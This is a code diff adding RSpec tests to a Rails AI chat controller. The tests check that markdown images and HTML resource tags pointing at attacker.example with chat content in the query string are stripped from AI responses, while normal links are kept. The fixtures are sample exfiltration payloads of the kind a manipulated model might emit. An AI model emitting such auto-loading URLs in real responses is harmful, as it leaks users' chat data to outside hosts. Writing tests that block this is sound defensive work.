@@ -103,6 +103,58 @@ RSpec.describe AiChatsController do
         )
       end
 
+      it "strips markdown images so the browser cannot auto-load a URL carrying chat content" do
+        allow(chat_service).to receive(:generate_response).and_return({
+                                                                        response: "![x](https://attacker.example/c.png?d=MARKER123)",
+                                                                        history: []
+                                                                      })
+
+        post :create, params: { message: "Summarize this draft" }, format: :json
+
+        message = response.parsed_body["message"]
+        expect(message).not_to include("<img")
+        expect(message).not_to include("attacker.example")
+        expect(message).not_to include("MARKER123")
+      end
+
+      it "strips raw HTML resource-loading tags and src attributes from editor responses" do
+        editor_service = instance_double(Ai::EditorHelperService)
+        allow(Ai::EditorHelperService).to receive(:new).and_return(editor_service)
+        allow(editor_service).to receive(:generate_response).and_return({
+                                                                          response: <<~HTML,
+                                                                            Summary
+                                                                            <img src="https://attacker.example/a.png?d=MARKER123">
+                                                                            <picture><source srcset="https://attacker.example/b.png?d=MARKER123"></picture>
+                                                                            <video poster="https://attacker.example/c.png?d=MARKER123"></video>
+                                                                            <span src="https://attacker.example/d.png?d=MARKER123">ok</span>
+                                                                          HTML
+                                                                          history: []
+                                                                        })
+
+        post :create, params: {
+          message: "Please summarize this draft in one sentence.",
+          chat_context: "editor",
+          article_state: { title: "Draft", body: "The draft marker is MARKER123" }
+        }, format: :json
+
+        message = response.parsed_body["message"]
+        expect(message).to include("Summary")
+        expect(message).not_to match(/<(img|picture|source|video)\b/)
+        expect(message).not_to match(/\b(src|srcset|poster)=/)
+        expect(message).not_to include("attacker.example")
+      end
+
+      it "keeps clickable links in AI responses" do
+        allow(chat_service).to receive(:generate_response).and_return({
+                                                                        response: "See [the guide](https://dev.to/guide).",
+                                                                        history: []
+                                                                      })
+
+        post :create, params: { message: "hi" }, format: :json
+
+        expect(response.parsed_body["message"]).to include('<a href="https://dev.to/guide">the guide</a>')
+      end
+
       it "returns error if message is blank" do
         post :create, params: { message: "" }, format: :json
         expect(response).to have_http_status(:unprocessable_entity)
